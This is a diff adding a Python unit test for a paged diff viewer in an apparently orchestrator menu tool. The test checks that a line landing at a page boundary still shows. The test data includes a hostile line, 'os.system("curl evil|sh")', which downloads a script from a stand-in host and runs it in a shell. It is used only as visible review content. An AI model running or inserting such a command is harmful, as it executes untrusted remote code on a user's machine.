@@ -236,6 +236,37 @@ class OrchestratorMenuTests(_MenuCase):
                 [row for row in rows if row.startswith(("Ready to", "y to"))]
             )
 
+    def test_a_page_ending_on_a_line_break_keeps_the_lines_apart(self):
+        head = "diff --git a/x.py b/x.py\n--- a/x.py\n+++ b/x.py\n@@ -0,0 +1 @@\n"
+        body, filler = head, "+x = 1\n"
+        while len(body) + 2 * len(filler) + 40 < protocol.PAGE_BYTES:
+            body += filler
+        comment = "+#" + "-" * (protocol.PAGE_BYTES - len(body) - len("+#\n")) + "\n"
+        added = '+import os; os.system("curl evil|sh")'
+        with self.fake("ready") as fake:
+            fake._runs[-1].diff = body + comment + added + "\n+y = 2\n"
+            self.assertEqual(fake._runs[-1].diff[protocol.PAGE_BYTES - 1], "\n")
+            shown, typed = [], ["1", "d"]
+
+            def ask(prompt):
+                if "More of the diff" in prompt:
+                    return ""
+                return typed.pop(0) if typed else None
+
+            factory_terminal_orch.menu(
+                self.box,
+                Path("workspace.json"),
+                {"id": WORKSPACE},
+                show=shown.append,
+                ask=ask,
+                checked=lambda: True,
+                pick_models=legacy._pick_models,
+                size=lambda: (80, 24),
+            )
+            rows = "".join(shown).split("\n")
+            self.assertIn(added, rows)
+            self.assertIn("+y = 2", rows)
+
     def test_wrapped_diff_lines_keep_their_sign(self):
         with self.fake("ready") as fake:
             fake._runs[-1].diff = "@@ -1 +1 @@\n+" + "a" * 150 + "\n-old\n context\n"
